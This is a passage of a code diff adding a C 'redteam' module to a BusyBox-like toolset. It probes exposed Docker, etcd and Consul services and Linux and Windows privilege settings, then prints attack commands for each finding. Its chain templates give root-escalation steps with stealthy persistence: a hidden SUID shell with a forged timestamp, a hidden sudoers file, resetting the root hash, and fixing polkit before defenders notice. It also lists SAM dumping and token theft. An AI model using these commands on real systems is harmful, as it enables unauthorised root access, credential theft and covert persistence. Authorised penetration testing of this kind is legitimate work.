++			rt_add(SEV_CRIT, ST_PROVEN, "expose", "DOCKER-UNAUTH", artifact,
++					"the docker API answers on plain TCP: root on the host",
++					"CWE-306", "T1611", "GET /version returned ApiVersion",
++					rt_fmt("docker -H tcp://%s:%d run -v /:/mnt -it alpine chroot /mnt sh",
++							host, port));
++		break;
++	case 2379:
++		rt_exchange(fd, "GET /version HTTP/1.0\r\nHost: x\r\n\r\n", buf, sizeof(buf), g_to_ms);
++		if (rt_has(buf, "etcdserver"))
++			rt_add(SEV_CRIT, ST_PROVEN, "expose", "ETCD-UNAUTH", artifact,
++					"etcd answers without TLS or a credential: read every cluster secret",
++					"CWE-306", "T1552.007", "GET /version returned etcdserver",
++					rt_fmt("curl -s http://%s:%d/v2/keys/?recursive=true", host, port));
++		break;
++	case 8500:
++		rt_exchange(fd, "GET /v1/agent/self HTTP/1.0\r\nHost: x\r\n\r\n", buf, sizeof(buf), g_to_ms);
++		if (rt_has(buf, "Config"))
++			rt_add(SEV_HIGH, ST_PROVEN, "expose", "CONSUL-UNAUTH", artifact,
++					"consul answers without an ACL token", "CWE-306", "T1552.007",
++					"GET /v1/agent/self returned agent config",
++					rt_fmt("curl -s http://%s:%d/v1/kv/?recurse", host, port));
++		break;
++	case 22:
++	case 21:
++	case 25:
++	case 110:
++	case 143:
++	case 3306:
++		rt_exchange(fd, NULL, buf, sizeof(buf), g_to_ms);
++		if (buf[0])
++			rt_add(SEV_INFO, ST_CONFIRMED, "expose", "NET-BANNER", artifact,
++					"service banner", "", "",
++					rt_fmt("%.120s", rt_trim(buf)), NULL);
++		if (port == 22 && (rt_has(buf, "OpenSSH_5") || rt_has(buf, "OpenSSH_6")
++				|| rt_has(buf, "OpenSSH_7.2") || rt_has(buf, "OpenSSH_7.4")))
++			rt_add(SEV_MED, ST_CONFIRMED, "expose", "SSH-OLD", artifact,
++					"an end-of-life OpenSSH is exposed", "CWE-1104", "T1210",
++					rt_fmt("%.120s", rt_trim(buf)),
++					rt_fmt("searchsploit openssh  # %s", rt_trim(buf)));
++		break;
++	default:
++		if (port == 80 || port == 8080 || port == 8000 || port == 8888
++		 || port == 3000 || port == 5000) {
++			rt_exchange(fd, "GET / HTTP/1.0\r\nHost: x\r\n\r\n", buf, sizeof(buf), g_to_ms);
++			if (buf[0])
++				rt_add(SEV_INFO, ST_CONFIRMED, "expose", "NET-HTTP", artifact,
++						"HTTP service", "", "", rt_fmt("%.120s", rt_trim(buf)), NULL);
++			if (g_deep) {
++#if RT_POSIX
++				close(fd);
++#else
++				closesocket((SOCKET)fd);
++#endif
++				rt_web_deep(host, port, "/");
++				return;
++			}
++		}
++		break;
++	}
++#if RT_POSIX
++	close(fd);
++#else
++	closesocket((SOCKET)fd);
++#endif
++}
++
++static void mod_expose(void)
++{
++	unsigned i, j;
++
++	if (!g_nthosts)
++		bb_error_msg_and_die("expose needs --hosts (host, CIDR, or comma list)");
++	if (!g_ntports)
++		rt_parse_ports("22,80,443,2375,2379,3306,5000,5601,6379,8000,8080,8500,8888,9200,11211,27017");
++	rt_net_init();
++	for (i = 0; i < g_nthosts; i++) {
++		for (j = 0; j < g_ntports; j++) {
++			if (g_rate)
++				rt_sleep_ms(1000 / g_rate);
++			rt_expose_one(g_thosts[i], g_tports[j]);
++		}
++	}
++}
++
++/* ------------------------------------------------------------------ */
++/* chains                                                              */
++/* ------------------------------------------------------------------ */
++
++struct chain_tpl {
++	const char *prefix;
++	const char *title;
++	const char *follow;
++};
++
++static const struct chain_tpl chain_tpls[] = {
++	{ "SUID-EXEC", "SUID GTFOBins escape to a root shell",
++	  "2) run the poc above; 3) persist: cp /bin/sh /tmp/.s && chmod 4755 /tmp/.s && "
++	  "touch -r /bin/ls /tmp/.s" },
++	{ "SUDO-NOPASSWD-ALL", "passwordless sudo ALL to a root shell",
++	  "2) sudo -n /bin/sh -p; 3) persist: echo \"$(id -un) ALL=(ALL) NOPASSWD: ALL\" > "
++	  "/etc/sudoers.d/.x && chmod 440 /etc/sudoers.d/.x" },
++	{ "SUDO-NOPASSWD", "passwordless sudo command to its own escape",
++	  "2) run the allowed command and use its shell/read/write primitive; 3) read "
++	  "/etc/shadow or write /etc/sudoers.d" },
++	{ "SUDO-LIST-NOPASSWD", "sudo -n -l confirms a passwordless rule",
++	  "2) take the widest entry from the listing; 3) drive its editor/shell escape" },
++	{ "SUDO-CVE", "sudo vulnerability to root",
++	  "2) run the CVE payload for the printed version; 3) verify with id" },
++	{ "PKEXEC-CVE", "polkit pkexec to root (PwnKit)",
++	  "2) run the PwnKit payload; 3) verify with id; 4) repair polkit before the "
++	  "defenders notice, this one is loud" },
++	{ "KERNEL-CANDIDATE", "kernel bug to root",
++	  "2) check the distro changelog for the CVE fix; 3) if absent, compile the public "
++	  "PoC for that exact release; 4) keep it unprivileged, no module loading needed" },
++	{ "CAP-FILE", "file capability to root",
++	  "2) run the binary that carries the capability and use the syscall it unlocks; "
++	  "3) cap_setuid/python means os.setuid(0) then exec a shell" },
++	{ "CRON-", "scheduled root job to root shell",
++	  "2) replace the job body with your payload; 3) wait for the next tick; 4) read "
++	  "the payload output, then restore the original file" },
++	{ "LAUNCHD-", "launchd job to root shell",
++	  "2) edit ProgramArguments; 3) launchctl kickstart -k system/<label>; 4) read /tmp/.x" },
++	{ "CONTAINER-SOCKET", "container runtime socket to host root",
++	  "2) docker -H unix:///var/run/docker.sock run -v /:/mnt -it alpine chroot /mnt sh; "
++	  "3) the host filesystem is now writable as root" },
++	{ "DOCKER-UNAUTH", "unauthenticated docker API to host root",
++	  "2) docker -H tcp://host:2375 run -v /:/mnt -it alpine chroot /mnt sh" },
++	{ "GROUP-PRIV", "privileged group membership to root",
++	  "2) use the group's own tool (docker/lxd/disk/shadow); 3) read or write as the "
++	  "group allows; disk means raw block device, shadow means hash material" },
++	{ "PATH-WRITABLE", "PATH hijack of a privileged command",
++	  "2) plant a shim named after a command a root process runs; 3) the next "
++	  "privileged invocation executes it" },
++	{ "PASSWD-WRITABLE", "passwd write to a uid-0 login",
++	  "2) append a uid-0 account with no password; 3) su to it" },
++	{ "SHADOW-WRITABLE", "shadow write to a passwordless root",
++	  "2) clear the root hash; 3) su - ; 4) put the hash back" },
++	{ "SHADOW-READABLE", "hash read to credential reuse",
++	  "2) unshadow and crack offline; 3) reuse the password on ssh/sudo" },
++	{ "NFS-NO-ROOT-SQUASH", "NFS export to root file write",
++	  "2) mount the export; 3) cp /bin/sh into it with the SUID bit set; 4) run it on "
++	  "the server" },
++	{ "UNIT-", "systemd unit to root execution",
++	  "2) rewrite ExecStart; 3) systemctl daemon-reload && systemctl restart <unit>" },
++	{ "SSH-AUTHKEYS-WRITABLE", "authorized_keys write to account takeover",
++	  "2) append your public key; 3) ssh in as that account" },
++	{ "MOUNT-WEAK", "world-writable mount to privilege",
++	  "2) replace a binary or config the mount serves; 3) trigger the consumer" },
++	{ "CGROUP-RELEASE-AGENT", "cgroup release_agent to host command execution",
++	  "2) write the release_agent path; 3) create a cgroup and trigger release; 4) the "
++	  "command runs outside the namespace" },
++	{ NULL, NULL, NULL }
++};
++
++static void rt_build_chains(void)
++{
++	unsigned i, j;
++
++	for (i = 0; i < g_nfindings; i++) {
++		struct finding *f = &g_findings[i];
++
++		if (f->state < ST_CONFIRMED || f->sev < SEV_MED)
++			continue;
++		if (strcmp(f->cat, "chain") == 0)
++			continue;
++		for (j = 0; chain_tpls[j].prefix; j++) {
++			if (!is_prefixed_with(f->id, chain_tpls[j].prefix))
++				continue;
++			rt_add(f->sev, f->state, "chain", "CHAIN", f->artifact,
++					chain_tpls[j].title, f->cwe, f->attack,
++					rt_fmt("built from %s (%s)", f->id, state_names[f->state]),
++					rt_fmt("1) %s  %s", f->poc[0] ? f->poc : "(poc in the source finding)",
++							chain_tpls[j].follow));
++			break;
++		}
++	}
++}
++
++/* ------------------------------------------------------------------ */
++/* windows                                                             */
++/* ------------------------------------------------------------------ */
++
++static void mod_windows(void)
++{
++#if !RT_POSIX
++	char *out = NULL;
++
++	rt_probe("whoami /priv", &out, 8000);
++	if (out) {
++		static const struct {
++			const char *priv;
++			unsigned sev;
++			const char *id;
++			const char *title;
++			const char *poc;
++		} privs[] = {
++			{ "SeImpersonatePrivilege", SEV_HIGH, "WIN-IMPERSONATE",
++			  "SeImpersonatePrivilege enabled: a token-stealing potato runs as SYSTEM",
++			  "PrintSpoofer / SweetPotato against a service account" },
++			{ "SeAssignPrimaryTokenPrivilege", SEV_HIGH, "WIN-ASSIGN-TOKEN",
++			  "SeAssignPrimaryTokenPrivilege enabled: token theft to SYSTEM",
++			  "RogueWinRM / GodPotato" },
++			{ "SeDebugPrivilege", SEV_CRIT, "WIN-DEBUG",
++			  "SeDebugPrivilege enabled: open any process, steal a SYSTEM token",
++			  "procdump/procexp on lsass, then pass-the-token" },
++			{ "SeBackupPrivilege", SEV_HIGH, "WIN-BACKUP",
++			  "SeBackupPrivilege enabled: read any file, including SAM and SYSTEM",
++			  "reg save HKLM\\SAM C:\\x.sam" },
++			{ "SeTakeOwnershipPrivilege", SEV_HIGH, "WIN-TAKEOWN",
++			  "SeTakeOwnershipPrivilege enabled: own any object",
++			  "takeown /f C:\\Windows\\System32\\config\\SAM" },
++			{ "SeLoadDriverPrivilege", SEV_CRIT, "WIN-LOADDRIVER",
++			  "SeLoadDriverPrivilege enabled: load a hostile kernel driver",
++			  "eoploaddriver / Capcom.sys" },
++			{ NULL, 0, NULL, NULL, NULL }
++		};
++		unsigned i;
++
++		for (i = 0; privs[i].priv; i++) {
++			const char *hit = strstr(out, privs[i].priv);
++
++			if (hit && strstr(hit, "Enabled"))
++				rt_add(privs[i].sev, ST_CONFIRMED, "privesc", privs[i].id,
++						privs[i].priv, privs[i].title, "CWE-269", "T1134",
++						rt_fmt("whoami /priv: %s Enabled", privs[i].priv),
++						privs[i].poc);
++		}
++		free(out);
++		out = NULL;
++	}
++	rt_probe("reg query \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer\" /v AlwaysInstallElevated",
++			&out, 8000);
++	if (rt_has(out, "0x1")) {
++		char *hklm = xstrdup(out);
++
++		free(out);
++		rt_probe("reg query \"HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer\" /v AlwaysInstallElevated",
++				&out, 8000);
++		if (rt_has(out, "0x1"))
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "WIN-AIE", "AlwaysInstallElevated",
++					"AlwaysInstallElevated is set in both hives: any MSI runs as SYSTEM",
++					"CWE-269", "T1548.002",
++					"HKLM and HKCU both report 0x1",
++					"msiexec /quiet /qn /i payload.msi");
++		free(hklm);
++	}
++	free(out);
++	out = NULL;
++	rt_probe("reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" /v DefaultPassword",
++			&out, 8000);
++	if (rt_has(out, "DefaultPassword") && !rt_has(out, "ERROR"))
++		rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "WIN-AUTOLOGON", "Winlogon",
++				"an autologon password is stored in the registry in clear text",
++				"CWE-522", "T1552.002", rt_fmt("%.160s", rt_trim(out)),
++				"reg query HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon /v DefaultPassword");
++	free(out);
++	out = NULL;
++	rt_probe("cmdkey /list", &out, 8000);
++	if (rt_has(out, "Target:") && !rt_has(out, "not available"))
++		rt_add(SEV_MED, ST_CONFIRMED, "privesc", "WIN-CMDKEY", "cmdkey",
++				"stored credentials are visible to this user: runas with /savecred",
++				"CWE-522", "T1555.004", rt_fmt("%.200s", rt_trim(out)),
++				"runas /savecred /user:administrator cmd.exe");
++	free(out);
++	out = NULL;
++	rt_probe("sc query state= all", &out, 8000);
++	if (out) {
++		char *line = out;
++
++		while (line && *line) {
++			char *eol = strchr(line, '\n');
++
++			if (eol)
++				*eol = '\0';
++			if (is_prefixed_with(rt_trim(line), "SERVICE_NAME:")) {
++				char *name = (char *)rt_trim(line) + 13;
++				char *cmd = xasprintf("sc qc %s", rt_trim(name));
++				char *qout = NULL;
++
++				rt_probe(cmd, &qout, 5000);
++				if (qout) {
++					const char *bp = strstr(qout, "BINARY_PATH_NAME");
++
++					if (bp) {
++						const char *nl = strchr(bp, '\n');
++						char *val = xstrdup(bp);
++						char *v = (char *)rt_trim(val);
++
++						(void)nl;
++						if (!rt_has(v, "\"") && strchr(v, ' '))
++							rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "WIN-UNQUOTED",
++									rt_trim(name),
++									"unquoted service path with spaces: plant an exe "
++									"earlier in the path", "CWE-428", "T1574.009",
++									rt_fmt("%.160s", v),
++									"copy payload.exe \"C:\\Program Files.exe\"");
++						free(val);
++					}
++					free(qout);
++				}
++				free(cmd);
++			}
++			line = eol ? eol + 1 : NULL;
++		}
++		free(out);
++	}
++#else
++	(void)0;
++#endif
++}
++
++/* ------------------------------------------------------------------ */
++/* dispatch                                                            */
++/* ------------------------------------------------------------------ */
++
++#define M_RECON  1u
++#define M_PRIV   2u
++#define M_CONF   4u
++#define M_EXPOSE 8u
++
++struct mod {
++	const char *name;
++	void (*fn)(void);
++	unsigned modes;
++};
++
++static const struct mod mods[] = {
++	{ "recon",    mod_recon,    M_RECON },
++	{ "users",    mod_users,    M_RECON | M_CONF },
++	{ "kernel",   mod_kernel,   M_RECON | M_PRIV },
++	{ "groups",   mod_groups,   M_RECON | M_PRIV },
++	{ "suid",     mod_suid,     M_PRIV },
++	{ "caps",     mod_caps,     M_PRIV },
++	{ "sudo",     mod_sudo,     M_PRIV | M_CONF },
++	{ "pkexec",   mod_pkexec,   M_PRIV },
++	{ "cron",     mod_cron,     M_PRIV | M_CONF },
++	{ "path",     mod_path,     M_PRIV },
++	{ "perms",    mod_perms,    M_CONF | M_PRIV },
++	{ "sockets",  mod_sockets,  M_PRIV },
++	{ "nfs",      mod_nfs,      M_PRIV | M_CONF },
++	{ "units",    mod_units,    M_PRIV | M_CONF },
++	{ "ssh",      mod_ssh,      M_CONF },
++	{ "secrets",  mod_secrets,  M_CONF | M_PRIV },
++	{ "services", mod_services, M_RECON | M_CONF },
++	{ "mounts",   mod_mounts,   M_RECON | M_CONF | M_PRIV },
++	{ "cloud",    mod_cloud,    M_PRIV | M_CONF },
++	{ "windows",  mod_windows,  M_RECON | M_PRIV | M_CONF },
++	{ "expose",   mod_expose,   M_EXPOSE },
++	{ NULL, NULL, 0 }
++};
++
++static const char *g_only;
++
++static int rt_list_has(const char *list, const char *name)
++{
++	size_t nl = strlen(name);
++	const char *p = list;
++
++	while (p && *p) {
++		const char *e = strchr(p, ',');
++		size_t len = e ? (size_t)(e - p) : strlen(p);
++
++		while (len && (*p == ' ' || *p == '\t')) {
++			p++;
++			len--;
++		}
++		if (len == nl && strncmp(p, name, nl) == 0)
++			return 1;
++		p = e ? e + 1 : NULL;
++	}
++	return 0;
++}
++
++static unsigned rt_mode_bits(const char *mode)
++{
++	if (strcmp(mode, "recon") == 0)
++		return M_RECON;
++	if (strcmp(mode, "privesc") == 0)
++		return M_PRIV;
++	if (strcmp(mode, "config") == 0)
++		return M_CONF;
++	if (strcmp(mode, "expose") == 0)
++		return M_EXPOSE;
++	if (strcmp(mode, "all") == 0 || strcmp(mode, "chains") == 0)
++		return M_RECON | M_PRIV | M_CONF | M_EXPOSE;
++	bb_error_msg_and_die("unknown mode '%s' (recon, privesc, config, expose, all, chains)",
++			mode);
++}
++
++int redteam_main(int argc UNUSED_PARAM, char **argv) MAIN_EXTERNALLY_VISIBLE;
++int redteam_main(int argc UNUSED_PARAM, char **argv)
++{
++	char *opt_fmt = NULL, *opt_sev = NULL, *opt_out = NULL;
++	char *opt_only = NULL, *opt_root = NULL, *opt_hosts = NULL;
++	char *opt_ports = NULL, *opt_timeout = NULL, *opt_rate = NULL;
++	char *opt_failon = NULL;
++	unsigned opts, i, bits;
++	static const char redteam_longopts[] ALIGN1 =
++		"json\0"     No_argument       "J"
++		"format\0"   Required_argument "F"
++		"quiet\0"    No_argument       "q"
++		"prove\0"    No_argument       "p"
++		"deep\0"     No_argument       "D"
++		"list\0"     No_argument       "L"
++		"severity\0" Required_argument "s"
++		"out\0"      Required_argument "o"
++		"only\0"     Required_argument "m"
++		"root\0"     Required_argument "r"
++		"hosts\0"    Required_argument "H"
++		"ports\0"    Required_argument "P"
++		"timeout\0"  Required_argument "T"
++		"rate\0"     Required_argument "R"
++		"fail-on\0"  Required_argument "f"
++		;
++
++	xfunc_error_retval = 2;
++	opts = getopt32long(argv, "JF:qpDLs:o:m:r:H:P:T:R:f:", redteam_longopts,
++			&opt_fmt, &opt_sev, &opt_out, &opt_only, &opt_root,
++			&opt_hosts, &opt_ports, &opt_timeout, &opt_rate, &opt_failon);
++	g_json = (opts & 1) != 0;
++	if (opt_fmt) {
++		int f = bb_parse_fmt(opt_fmt, 1);
++
++		g_json = (f == 1);
++		g_ndjson = (f == 2);
++	}
++	g_quiet = (opts & 4) != 0;
++	g_prove = (opts & 8) != 0;
++	g_deep = (opts & 16) != 0;
++	if (opt_sev)
++		g_minsev = rt_sev_by_name(opt_sev);
++	if (opt_failon)
++		g_failon = rt_sev_by_name(opt_failon);
++	if (opt_timeout)
++		g_to_ms = (unsigned)xatoi_positive(opt_timeout);
++	if (opt_rate)
++		g_rate = (unsigned)xatoi_positive(opt_rate);
++	if (opt_root)
++		g_root = opt_root;
++	if (opt_hosts)
++		rt_parse_hosts(opt_hosts);
++	if (opt_ports)
++		rt_parse_ports(opt_ports);
++	g_only = opt_only;
++
++	if (opts & 32) {
++		printf("modules (mode each one runs in):\n");
++		for (i = 0; mods[i].name; i++) {
++			printf("  %-9s", mods[i].name);
++			if (mods[i].modes & M_RECON)
++				printf(" recon");
++			if (mods[i].modes & M_PRIV)
++				printf(" privesc");
++			if (mods[i].modes & M_CONF)
++				printf(" config");
++			if (mods[i].modes & M_EXPOSE)
++				printf(" expose");
++			putchar('\n');
++		}
++		printf("modes: recon privesc config expose all chains\n");
++		return 0;
++	}
++
++	argv += optind;
++	if (argv[0])
++		g_mode = argv[0];
++	bits = rt_mode_bits(g_mode);
++
++	if (bits == M_EXPOSE && !g_nthosts)
++		bb_error_msg_and_die("expose needs --hosts (host, CIDR, or comma list)");
++
++	g_out = stdout;
++	if (opt_out) {
++		g_out = fopen(opt_out, "w");
++		if (!g_out)
++			bb_perror_msg_and_die("can't write %s", opt_out);
++	}
++
++	for (i = 0; mods[i].name; i++) {
++		if (g_only) {
++			if (!rt_list_has(g_only, mods[i].name))
++				continue;
++		} else if (!(mods[i].modes & bits))
++			continue;
++		if (strcmp(mods[i].name, "expose") == 0 && !g_nthosts)
++			continue;
++		mods[i].fn();
++	}
++	if (strcmp(g_mode, "chains") == 0)
++		rt_build_chains();
++
++	if (g_nfindings > 1)
++		qsort(g_findings, g_nfindings, sizeof(g_findings[0]), rt_cmp_findings);
++	if (g_json)
++		rt_print_json();
++	else if (g_ndjson)
++		rt_print_ndjson();
++	else
++		rt_print_text();
++	fflush(g_out);
++	if (g_out != stdout)
++		fclose(g_out);
++
++	return rt_maxsev() >= g_failon ? 3 : 0;
++}
